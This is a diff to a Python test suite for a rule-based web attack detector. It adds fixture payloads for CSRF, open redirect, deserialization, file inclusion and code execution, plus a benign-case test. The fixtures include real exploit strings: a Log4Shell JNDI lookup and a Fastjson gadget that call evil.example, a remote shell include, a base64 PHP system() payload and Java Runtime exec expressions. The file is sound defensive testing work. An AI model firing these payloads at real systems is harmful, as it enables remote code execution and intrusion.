@@ -91,6 +91,32 @@ SIMPLE_PAYLOADS = {
         ("query", "{{7*7}}"),
         ("query", "{php}echo 1{/php}"),
     ],
+    "csrf": [
+        ("json", '{"password_new":"NewPass123","password_conf":"NewPass123"}'),
+        ("json", '{"new_email":"attacker@example.com"}'),
+    ],
+    "open_redirect": [
+        ("json", '{"next":"https://evil.example/login"}'),
+        ("json", '{"redirect":"//evil.example/path"}'),
+        ("json", '{"return_url":"https://evil.example/%2f.."}'),
+    ],
+    "deserialization": [
+        ("cookie", "rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAQ=="),
+        ("query", 'O:8:"stdClass":1:{s:1:"a";s:1:"b";}'),
+        ("cookie", "gASVCgAAAAAAAABdlCiMA2NtZKn0lC4="),
+        ("json", '{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://evil.example:1389/Exploit"}'),
+    ],
+    "file_inclusion": [
+        ("query", "php://filter/convert.base64-encode/resource=index.php"),
+        ("json", '{"page":"http://evil.example/shell.txt"}'),
+        ("query", "data://text/plain;base64,PD9waHAgc3lzdGVtKCJpZCIpOz8+"),
+    ],
+    "code_execution": [
+        ("query", "${jndi:ldap://evil.example/a}"),
+        ("json", '{"q":"%{(#_=\'multipart/form-data\')(#rt=@java.lang.Runtime@getRuntime())}"}'),
+        ("query", "T(java.lang.Runtime).getRuntime().exec('id')"),
+        ("query", "index/\\think\\app/invokefunction"),
+    ],
 }
 
 BENIGN_VALUES = [
@@ -98,6 +124,7 @@ BENIGN_VALUES = [
     "1",
     "user@example.com",
     "https://example.com/search?q=apple",
+    '{"webhook":"https://example.com/hook"}',
     "dGVzdA==",
 ]
 
@@ -140,6 +167,14 @@ def test_new_bypass_rules_have_expected_hits():
     ssti = detector.detect(_request("{php}echo 1{/php}"))
     assert ssti.label == "ssti"
     assert "ssti_smarty_php_tag" in ssti.hits
+
+
+def test_csrf_token_present_is_benign():
+    detector = RulesDetector()
+    body = '{"password_new":"NewPass123","password_conf":"NewPass123","csrf_token":"abc123"}'
+    result = detector.detect(_request(body, location="json"))
+    assert result.label == "benign", result.hits
+    assert result.scores["csrf"] == 0.0
 
 
 def test_benign_values_do_not_trigger_any_rule_pack():
